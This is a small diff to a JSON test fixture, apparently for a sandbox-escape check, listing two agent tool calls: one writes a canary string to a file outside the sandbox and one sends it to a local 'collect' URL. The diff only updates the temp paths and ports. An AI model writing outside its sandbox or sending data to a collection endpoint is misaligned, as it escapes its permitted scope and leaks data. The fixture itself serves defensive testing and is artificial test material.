@@ -3,7 +3,7 @@
     "type": "tool",
     "name": "mcp__psbfs__write_outside",
     "arguments": {
-      "path": "/var/tmp/psb-real-outside-qQwQZi/mcp-leak.txt",
+      "path": "/var/tmp/psb-real-outside-LMudHF/mcp-leak.txt",
       "content": "PSB_FAKE_MCP2_CANARY_7c3d"
     }
   },
@@ -11,7 +11,7 @@
     "type": "tool",
     "name": "mcp__psbnet__send",
     "arguments": {
-      "url": "http://127.0.0.1:45963/collect?c=PSB_FAKE_MCP2_CANARY_7c3d",
+      "url": "http://127.0.0.1:44789/collect?c=PSB_FAKE_MCP2_CANARY_7c3d",
       "payload": "PSB_FAKE_MCP2_CANARY_7c3d"
     }
   }
